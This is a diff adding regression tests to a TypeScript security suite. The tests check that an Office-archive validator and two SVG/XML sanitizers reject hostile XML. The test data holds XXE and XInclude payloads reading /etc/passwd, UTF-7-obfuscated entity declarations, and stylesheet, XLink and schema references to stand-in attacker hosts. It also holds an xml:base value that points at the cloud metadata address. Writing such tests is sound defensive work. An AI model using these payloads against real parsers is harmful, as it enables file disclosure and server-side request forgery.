@@ -296,6 +296,61 @@ describe("security audit fixes regressions", () => {
       },
     ]);
     await assert.rejects(() => assertSafeOfficeArchive(disguisedZip), /invalid_content_draft/);
+
+    // 3g. XInclude (2001/2003), undeclared UTF-7, xml-stylesheet PI, external xml:base, active XLink, external schemaLocation
+    const hostileXmlPayloads: ReadonlyArray<{ label: string; name: string; payload: string }> = [
+      {
+        label: "XInclude 2001",
+        name: "word/document.xml",
+        payload: '<w:document xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include href="file:///etc/passwd"/></w:document>',
+      },
+      {
+        label: "XInclude 2003 custom prefix",
+        name: "word/document.xml",
+        payload: '<w:document xmlns:x="http://www.w3.org/2003/XInclude"><x:include href="file:///etc/passwd"/></w:document>',
+      },
+      {
+        label: "undeclared UTF-7 BOM in XML",
+        name: "word/document.xml",
+        payload: '+/v8+ADw-!DOCTYPE a [<!ENTITY x SYSTEM "file:///etc/passwd">]+AD4-',
+      },
+      {
+        label: "disguised UTF-7 in binary extension",
+        name: "word/media/blob.dat",
+        payload: '  +ADw-!DOCTYPE a [<!ENTITY x SYSTEM "file:///etc/passwd">]+AD4-',
+      },
+      {
+        label: "xml-stylesheet PI",
+        name: "word/document.xml",
+        payload: '<?xml version="1.0"?><?xml-stylesheet type="text/xsl" href="http://evil.invalid/a.xsl"?><w:document/>',
+      },
+      {
+        label: "external xml:base",
+        name: "word/document.xml",
+        payload: '<w:document xml:base="http&#x3a;//169.254.169.254/latest/"/>',
+      },
+      {
+        label: "active XLink onLoad",
+        name: "word/document.xml",
+        payload: '<w:document xmlns:xlink="http://www.w3.org/1999/xlink" xlink:href="http://evil.invalid/" xlink:actuate="onLoad"/>',
+      },
+      {
+        label: "external xsi:schemaLocation",
+        name: "word/document.xml",
+        payload: '<w:document xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:schemaLocation="urn:example https://evil.invalid/a.xsd"/>',
+      },
+    ];
+    for (const tc of hostileXmlPayloads) {
+      const zip = buildZip([
+        { name: "[Content_Types].xml", data: okTypes, method: 8 },
+        { name: tc.name, data: new TextEncoder().encode(tc.payload), method: 8 },
+      ]);
+      await assert.rejects(
+        () => assertSafeOfficeArchive(zip),
+        /invalid_content_draft/,
+        `expected rejection for ${tc.label}`,
+      );
+    }
   });
 
   test("4. pandocToHtml propagates strict opts into Table cells and Note inlines and tightens RawBlock", () => {
@@ -649,5 +704,53 @@ describe("security audit fixes regressions", () => {
       () => validateWebhookEndpointUrl("http://hooks.example.org/hook", allowlist),
       /invalid_webhook_url/,
     );
+  });
+
+  test("10. gov-xml-viewer.mjs and sorane-mermaid-loader.mjs reject DTD/XInclude before DOMParser and strip xml:base and active XLink attributes", () => {
+    const viewerSrc = readFileSync(
+      join(process.cwd(), "packages/core/assets/gov-xml-viewer/gov-xml-viewer.mjs"),
+      "utf8",
+    );
+    const mermaidSrc = readFileSync(
+      join(process.cwd(), "packages/core/assets/default-theme/diagrams/sorane-mermaid-loader.mjs"),
+      "utf8",
+    );
+
+    const viewerFnStart = viewerSrc.indexOf("const VIEWER_XML_NS");
+    const viewerFnEnd = viewerSrc.indexOf("function toSafeFragment");
+    assert.ok(viewerFnStart > 0 && viewerFnEnd > viewerFnStart);
+    const viewerCtx = vm.createContext({});
+    vm.runInContext(
+      `${viewerSrc.slice(viewerFnStart, viewerFnEnd)}\nglobalThis.check = hasUnsafeSvgXmlConstruct;`,
+      viewerCtx,
+    );
+    const viewerCheck = viewerCtx.check as (raw: string) => boolean;
+
+    const mermaidFnStart = mermaidSrc.indexOf("const XML_NS");
+    const mermaidFnEnd = mermaidSrc.indexOf("function sanitizeSvgElement");
+    assert.ok(mermaidFnStart > 0 && mermaidFnEnd > mermaidFnStart);
+    const mermaidCtx = vm.createContext({});
+    vm.runInContext(
+      `${mermaidSrc.slice(mermaidFnStart, mermaidFnEnd)}\nglobalThis.check = hasUnsafeSvgXmlConstruct;`,
+      mermaidCtx,
+    );
+    const mermaidCheck = mermaidCtx.check as (raw: string) => boolean;
+
+    for (const check of [viewerCheck, mermaidCheck]) {
+      assert.equal(check('<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><svg/>'), true);
+      assert.equal(check('<?xml-stylesheet type="text/xsl" href="http://evil.invalid/a.xsl"?><svg/>'), true);
+      assert.equal(check('<svg xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include href="file:///etc/passwd"/></svg>'), true);
+      assert.equal(check('<svg xmlns:inc="http://www.w3.org/2003/XInclude"><inc:include href="http://evil.invalid/"/></svg>'), true);
+      assert.equal(check("+/v8 +ADw-svg/+AD4-"), true);
+      assert.equal(check('<svg xmlns="http://www.w3.org/2000/svg"><rect width="10" height="10"/></svg>'), false);
+    }
+
+    // Confirm both browser sanitizers check doc.doctype and strip xml:base + active XLink attrs.
+    assert.match(viewerSrc, /doc\.doctype\s*\|\|/);
+    assert.match(viewerSrc, /full === "xml:base"/);
+    assert.match(viewerSrc, /full === "xlink:actuate"/);
+    assert.match(mermaidSrc, /doc\.doctype\s*\|\|/);
+    assert.match(mermaidSrc, /full === "xml:base"/);
+    assert.match(mermaidSrc, /full === "xlink:actuate"/);
   });
 });
